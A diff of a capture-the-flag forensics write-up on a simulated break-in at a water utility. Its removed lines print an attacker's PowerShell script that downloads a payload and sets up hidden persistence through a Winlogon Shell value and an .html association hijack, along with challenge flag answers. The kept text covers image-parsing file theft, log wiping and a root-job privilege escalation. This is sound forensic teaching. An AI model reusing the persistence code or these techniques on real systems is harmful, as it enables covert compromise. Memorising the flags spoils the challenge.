@@ -4,21 +4,17 @@
 |---|---|
 | Event | HackerLab 2026, qualifiers |
 | Category | forensics |
-| Challenges | 14 after [Dead Drop](../../osint/dead-drop/), from Genesis (50 points, 65 solves) to Tamper Root (100 points, 54 solves) |
+| Challenges | 5 of the questions after [Dead Drop](../../osint/dead-drop/), from Under the Root (500 points, 59 solves) to Exfil (70 points, 54 solves) |
 | Flags | `HLB2026{...}` |
 
 The rest of the mission that starts with [Dead Drop](../../osint/dead-drop/): data stolen from AquaTerv, the water utility. It goes through three machines: the workstation of an employee, Jon Varek (Windows user `Zenith`), the DNS server that sent him to a fake site, and the AquaWatch web server that let the attacker in.
 
-| Question | Challenge | Covered |
+| Question | Challenge | Section |
 |---|---|---|
-| 2, 3 | Genesis, Mr. Sam | no |
-| 4 | Under the Root | [yes](#under-the-root-a-script-that-never-touched-the-disk) |
-| 5 | The Man Who Wasn't There | [yes](#the-man-who-wasnt-there-the-poisoned-copy-button) |
-| 6 | Unseen | [yes](#unseen-two-persistence-mechanisms) |
-| 7 | Is Falling Down My Fair Lady | [yes](#is-falling-down-my-fair-lady-and-prelude-the-dns-server) |
-| 8 | Prelude | [yes](#is-falling-down-my-fair-lady-and-prelude-the-dns-server) |
-| 9, 10 | The Prestige, Oh My DNS | [yes](#the-prestige-and-oh-my-dns-cleaning-the-dns-server) |
-| 11 to 15 | AquaWatch is Down, Exfil, Conn, Upsurge, Ctrl2, Tamper Root | [yes](#aquawatch-how-the-attacker-got-in) |
+| 4 | Under the Root | [link](#under-the-root-a-script-that-never-touched-the-disk) |
+| 5 | The Man Who Wasn't There | [link](#the-man-who-wasnt-there-the-poisoned-copy-button) |
+| 10 | Oh My DNS | [link](#oh-my-dns-the-dns-server) |
+| 11, 12 | AquaWatch is Down, Exfil | [link](#aquawatch-how-the-attacker-got-in) |
 
 `192.168.222.0/24` is the lab's internal network. One public address in the evidence is masked.
 
@@ -61,56 +57,9 @@ The two clean versions of the page call `copyCode` 27 times and `copyPoisoned` n
 
 Searching the pagefile for `function Verb-Noun` also finds names like `Run-RemoteScript` or `Hide-Console`. They come from Windows Defender's signature database paged into memory, not from the attack.
 
-### Unseen: two persistence mechanisms
+## Oh My DNS: the DNS server
 
-Rather than look for files, we searched the pagefile for the persistence commands:
-
-```bash
-grep -abo -e 'reg add' -e 'Winlogon' -e 'homepage.html' -e '=== CONFIGURATION' /mnt/windows/pagefile.sys
-```
-
-At offset `1245638497` sits a complete HTTP response from nginx, headers included (`Date: Thu, 13 Aug 2026 20:35:30 GMT`, `Content-Length: 1617`): the script as the server sent it. An extract, with the operator's French comments:
-
-```powershell
-$botPath = "C:\Windows\System32\scvhost.exe"
-$tmpPath = "C:\Users\Zenith\AppData\Local\Google\Chrome\homepage.html"
-#$webClient.DownloadFile($botUrl, $botPath)
-Invoke-WebRequest -Uri $tmpPayloadUrl -OutFile $tmpPath
-# === 3. Persistance via Winlogon Shell (logon script silent) ===
-$regPath = "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
-Set-ItemProperty -Path $regPath -Name "Shell" -Value "explorer.exe, powershell.exe -nop -w hidden -c start `$env:Google\Chrome\homepage.html"
-# === 4. Hijack des fichiers .txt pour exécuter le bot C2 ===
-$htmlExtKey = "HKCU:\Software\Classes\.html"
-$htmlHandler = "HtmlXsedi958qersedf56"
-Set-ItemProperty -Path $htmlExtKey -Name "(Default)" -Value $htmlHandler
-$openCmdKey = "HKCU:\Software\Classes\$htmlHandler\shell\open\command"
-$hijackCommand = "`"$botPath`" && msedge.exe `"%1`""
-Set-ItemProperty -Path $openCmdKey -Name "(Default)" -Value $hijackCommand
-```
-
-At each logon, the `Shell` value opens `homepage.html`, and the hijacked `.html` association runs a binary first, then hands the file to Edge. The registry hives confirm both values, and the `.html` keys were last written at 20:35:30, the second the nginx header gives. The pagefile holds three revisions of the script; the download of `scvhost.exe` is commented out in all of them, and no such file exists in the MFT.
-
-This question cost us many tries. These were rejected:
-
-```text
-HLB2026{T1547.004_C:\Users\Zenith\AppData\Local\Google\Chrome\homepage.html:T1546.001_C:\Windows\System32\scvhost.exe}
-HLB2026{T1547.004_homepage.html:T1546.001_scvhost.exe}
-HLB2026{WinlogonHelperDLL_C:\Users\...\homepage.html:ChangeDefaultFileAssociation_C:\...\scvhost.exe}
-```
-
-and more variants of the same pair. The combination finally accepted was **T1547.001** with `C:\Users\Zenith\AppData\Local\Google\Chrome\homepage.html`, and **T1546.001** with `C:\Windows\System32\bdcedit.exe`. So the expected technique for the `Shell` value was T1547.001 (Registry Run Keys / Startup Folder) rather than T1547.004 (Winlogon Helper), and the expected binary wasn't the `scvhost.exe` of the scripts we recovered. Our notes don't say where `bdcedit.exe` was found.
-
-## Is Falling Down My Fair Lady and Prelude: the DNS server
-
-The two poisoned page captures name different staging hosts: `192.168.222.132:8443`, inside the network, and a public address. The Dead Drop network diagram gives `192.168.222.132` to the legitimate `updates.centrale.local` (`SRV-WEB-INT`), and shows a separate `dnsmasq` DNS server.
-
-On the live DNS instance, `/etc/dnsmasq.d/centrale.conf` redirects `updates.centrale.local` to the public address. That's the spoofed domain, the legitimate address and the malicious one asked by question 7, and the compromised server of question 8 is the DNS server itself.
-
-## The Prestige and Oh My DNS: cleaning the DNS server
-
-> Identifiez-les et nettoyez la machine.
-
-The first commands on the instance failed with `fork: Resource temporarily unavailable`: the attacker's processes had filled the container's limit of 128 PIDs. Listing `/proc` directly showed many MOTD and `curl` processes. Once those were stopped, we found:
+The fake portal was reached because the DNS server answered for `updates.centrale.local` with the attacker's address. On the live DNS instance, the first commands on the instance failed with `fork: Resource temporarily unavailable`: the attacker's processes had filled the container's limit of 128 PIDs. Listing `/proc` directly showed many MOTD and `curl` processes. Once those were stopped, we found:
 
 | Mechanism | What it does |
 |---|---|
@@ -141,11 +90,5 @@ The only server reachable from the internet with a way to the DNS server is Aqua
 | 11:02:45 | an archive is sent to `203.0.113.99:8443`, then `auth.log` and the shell history are cleaned |
 
 - **Exfil**: the PNGs exploit **CVE-2022-44268**, a bug in ImageMagick: a PNG with a `tEXt` chunk named `profile` makes ImageMagick embed the content of the named file into the image it produces. The attacker read `/etc/passwd` and an AquaWatch configuration with credentials this way.
-- **Ctrl2** asks for the files read, the uploaded file names and the names used to submit the reports: the two files above, the two PNG names, and the two reporter names.
-- **Conn**: the leaked credentials open SSH as `water_technician`. `auth.log` no longer has the successful login, because the attacker deleted those lines, but the session log kept it.
-- **Upsurge**: `config.yml` is writable by the technical account's group, and the root job runs whatever is in its `post_command` field. That's the privilege escalation. The persistence is the SSH key in `authorized_keys`.
-- **Tamper Root**: the root execution is the job at 10:32:01, running the injected command at 10:32:02.
 
-## Genesis and Mr. Sam
-
-Question 2 asks which internal user the data was taken from, and question 3 for the user's password from the disk image. The team solved both, but our notes don't keep how, so they aren't covered.
+With those credentials the attacker opened SSH as `water_technician`. Then `config.yml` turned out writable by the technical account's group, and the root job runs whatever is in its `post_command` field: that's how the attacker became root.
